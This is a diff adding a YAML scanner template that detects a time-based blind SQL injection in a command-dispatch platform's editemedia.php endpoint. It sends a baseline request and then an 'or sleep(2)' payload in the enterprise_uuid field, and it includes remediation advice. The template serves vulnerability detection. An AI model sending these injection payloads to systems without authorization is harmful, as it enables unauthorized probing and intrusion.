@@ -1,0 +1,79 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2664
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /api/client/editemedia.php
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: enterprise_uuid=-1'or 0#
+    AdditionalParams: ""
+    Remark: 基线步骤：延时表达式替换为 0，测量响应耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /api/client/editemedia.php
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: enterprise_uuid=-1'or sleep(2)#
+    AdditionalParams: ""
+    Remark: 注入步骤：拼接延时载荷（仅延时探测，不取数）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 2000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - sqli
+  - info-leak
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 指挥调度平台editemedia.php存在SQL注入漏洞
+    Description: |-
+      指挥调度管理平台是一个专业针对通信行业的管理平台。该产品旨在提供高效的指挥调度和管理解决方案，以帮助通信运营商或相关机构实现更好的运营效率和服务质量。该平台提供强大的指挥调度功能，可以实时监控和管理通信网络设备、维护人员和工作任务等。用户可以通过该平台发送指令、调度人员、分配任务。指挥调度平台font style="color:rgb(248, 248, 242);background-color:rgb(45, 46, 49);"editemedia./fontfont style="color:rgb(139, 233, 253);background-color:rgb(45, 46, 49);"php/font存在SQL注入漏洞，攻击者可通过该漏洞获取数据库敏感信息。
+      基线时间盲注：第 1 步将延时表达式替换为 0 作基线；第 2 步注入 MySQL SLEEP 延时 2 秒；注入趟耗时 ≥ 基线 + 2000ms 即判定。基线同趟实测，只做延时探测不取数。
+      后端不支持该延时函数、接口需鉴权或网络抖动过大时漏报/偶发误判，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: ●hunter:web.body="app/structure/departments.php" ●特征
+  en:
+    Name: editemediaphpSQL SQL Injection (Time-based Blind)
+    Description: |-
+      Baseline time-based blind: step 1 replaces the delay expression with 0 as baseline; step 2 injects MySQL SLEEP delay of 2 s; >= baseline + 2000 ms confirms it. Delay probing only.
+      Misses when the backend lacks the delay function or the endpoint requires authentication; verify after a hit.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: editemediaphpSQL
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/f30e66e707a7c9eac171003ce7a93dc9
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
